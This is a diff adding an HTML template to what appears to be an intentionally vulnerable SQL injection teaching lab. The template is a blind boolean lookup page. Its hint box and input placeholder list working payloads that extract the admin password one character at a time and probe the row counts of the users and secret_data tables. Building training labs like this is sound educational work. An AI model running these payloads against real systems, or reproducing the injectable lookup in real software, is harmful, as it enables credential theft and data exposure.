@@ -1,0 +1,49 @@
+{% extends "base.html" %}
+{% block title %}Vulnerable Lookup{% endblock %}
+{% block content %}
+
+<div class="page-header">
+  <h1>Vulnerable Lookup <span class="badge-vuln">Attack 3 — Blind Boolean</span></h1>
+  <h2>App returns ONLY "found / not found" — still injectable</h2>
+</div>
+
+<div class="hint">
+  <h4>🎯 Attack payloads to try (user ID field)</h4>
+  <p style="margin-bottom:.4rem"><code>1 AND SUBSTR((SELECT password FROM users WHERE username='admin'),1,1)='S'</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ "found" confirms first char of admin password is 'S'</span></p>
+  <p style="margin-bottom:.4rem"><code>1 AND (SELECT COUNT(*) FROM secret_data)=3</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ "found" confirms secret_data has exactly 3 rows</span></p>
+  <p style="margin-bottom:.4rem"><code>1 AND (SELECT COUNT(*) FROM users)>2</code><br>
+     <span style="font-size:.78rem; color:#d97706">→ "found" confirms more than 2 users exist</span></p>
+  <p style="margin-top:.5rem; font-size:.75rem; color:var(--muted)">The app never shows data — but yes/no is enough to extract anything.</p>
+</div>
+
+<div class="card">
+  <h3>User lookup (returns only found / not found)</h3>
+  <form method="POST">
+    <div class="form-group">
+      <label>User ID</label>
+      <input type="text" name="uid" placeholder="Try: 1 AND SUBSTR((SELECT password FROM users WHERE username='admin'),1,1)='S'" value="{{ request.form.get('uid','') }}" style="font-family:'Courier New'; font-size:.82rem">
+    </div>
+    <button type="submit">Lookup</button>
+  </form>
+</div>
+
+{% if sql %}
+<div class="card">
+  <h3>SQL executed</h3>
+  <div class="sql-box">{{ sql }}</div>
+</div>
+{% endif %}
+
+{% if error %}
+<div class="result-fail">✗ {{ error }}</div>
+{% elif found is not none %}
+  {% if found %}
+  <div class="result-success"><strong>✓ User found</strong> — the injected condition evaluated to TRUE</div>
+  {% else %}
+  <div class="result-fail"><strong>✗ User not found</strong> — the injected condition evaluated to FALSE</div>
+  {% endif %}
+{% endif %}
+
+{% endblock %}
